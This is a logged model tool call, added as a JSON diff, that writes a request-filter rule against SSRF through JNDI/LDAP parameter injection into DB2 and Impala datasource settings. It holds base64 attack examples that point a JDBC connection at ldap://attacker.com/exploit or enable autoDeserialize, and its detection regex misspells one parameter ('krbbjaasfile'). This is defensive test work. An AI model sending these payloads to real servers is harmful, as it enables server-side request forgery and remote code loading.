@@ -1,0 +1,145 @@
+{
+ "request_sha256": "a36cee7f97b7acacee4d1c836adb6918c4fc7baaaca88412c24e2ab8e96c11a7",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "ssrf",
+          "capability": "An attacker who can create or update a DB2 or Impala datasource can inject LDAP/JNDI parameters (ldap://, ldaps://, java.naming.factory.initial, java.naming.provider.url, krbJAASFile, jndi, autoDeserialize, etc.) into the JDBC connection string or extraParams, causing the server to make arbitrary outbound connections when the datasource is validated or used.",
+          "invariant": "The DB2 and Impala datasource configuration must not contain any of the blacklisted dangerous parameters (ldap://, ldaps://, java.naming.factory.initial, java.naming.provider.url, rmi, krbJAASFile, jndi, autoDeserialize, connectionProperties, initSQL, etc.) in either the jdbcUrl or extraParams fields, as these enable SSRF via JDBC driver behavior.",
+          "attacker_inputs": "POST /datasource (create) and PUT /datasource (update) with JSON body containing type=db2 or type=impala and a configuration object with jdbcUrl and/or extraParams fields containing blacklisted parameter strings (e.g., ldap://attacker.com, java.naming.provider.url=ldap://attacker.com). The configuration is base64-encoded in the request.",
+          "legitimate_traffic": "Authenticated users creating/updating legitimate DB2 or Impala datasources with normal connection parameters (host, port, database, schema, standard JDBC properties). The configuration is base64-encoded JSON.",
+          "surface_scope": "several_routes",
+          "methods": [
+           "POST",
+           "PUT"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block datasource create/update requests for DB2 and Impala types when the base64-decoded configuration contains any of the blacklisted dangerous parameter strings in jdbcUrl or extraParams. The fix adds these parameters to illegalParameters lists and validates them in getJdbc(). We catch the attack at the HTTP edge by decoding the base64 configuration and scanning for the dangerous strings.",
+           "methods": [
+            "POST",
+            "PUT"
+           ],
+           "path_match": "route",
+           "path": "/datasource",
+           "conditions": [
+            {
+             "target": "ARGS:type",
+             "operator": "rx",
+             "value": "^(db2|impala)$",
+             "transforms": [
+              "lowercase"
+             ]
+            },
+            {
+             "target": "ARGS:configuration",
+             "operator": "rx",
+             "value": "(ldap://|ldaps://|java\\.naming\\.factory\\.(initial|object|state)|java\\.naming\\.provider\\.url|rmi|krbbjaasfile|krb5\\.conf|jndi|autodeserialize|connectionproperties|initsql)",
+             "transforms": [
+              "base64Decode",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiamRiYzpkYjI6Ly9sb2NhbGhvc3Q6NTAwMDAvU0FNUExFIiwiZXh0cmFQYXJhbXMiOiJsZGFwOi8vYXR0YWNrZXIuY29tL2V4cGxvaXQifQ==\"}"
+          },
+          {
+           "method": "PUT",
+           "target": "/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":1,\"type\":\"impala\",\"configuration\":\"eyJqZGJjVXJsIjoiamRiYzppbXBhbGE6Ly9sb2NhbGhvc3Q6MjEwNTAvZGVmYXVsdCIsImV4dHJhUGFyYW1zIjoiamF2YS5uYW1pbmcuZmFjdG9yeS5pbml0aWFsPWNvbS5zdW4uam5kaS5sZGFwLkxkYXBDdHhGYWN0b3J5IiwiaWRlbnRpdHkiOiJ0ZXN0In0=\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"configuration\":\"eyJqZGJjVXJsIjoiamRiYzpkYjI6Ly9sb2NhbGhvc3Q6NTAwMDAvU0FNUExFIiwiZXh0cmFQYXJhbXMiOiJhdXRvRGVzZXJpYWxpemU9dHJ1ZSJ9\"}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"db2\",\"configuration\":\"eyJob3N0IjoibG9jYWxob3N0IiwicG9ydCI6NTAwMDAsImRhdGFCYXNlIjoiU0FNUExFIiwidXNlcm5hbWUiOiJhZG1pbiIsInBhc3N3b3JkIjoic2VjcmV0In0=\"}"
+          },
+          {
+           "method": "PUT",
+           "target": "/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"id\":1,\"type\":\"impala\",\"configuration\":\"eyJob3N0IjoibG9jYWxob3N0IiwicG9ydCI6MjEwNTAiLCJkYXRhYmFzZSI6ImRlZmF1bHQiLCJ1c2VybmFtZSI6ImFkbWluIiwicGFzc3dvcmQiOiJzZWNyZXQifQ==\"}"
+          },
+          {
+           "method": "POST",
+           "target": "/datasource",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "body": "{\"type\":\"mysql\",\"configuration\":\"eyJob3N0IjoibG9jYWxob3N0IiwicG9ydCI6MzMwNiwiZGF0YWJhc2UiOiJ0ZXN0IiwidXNlcm5hbWUiOiJhZG1pbiIsInBhc3N3b3JkIjoic2VjcmV0In0=\"}"
+          }
+         ]
+        },
+        "id": "call-d3bc6bda-1fae-4239-943f-3718623d24aa"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 26855,
+   "candidatesTokenCount": 1871,
+   "thoughtsTokenCount": 302
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
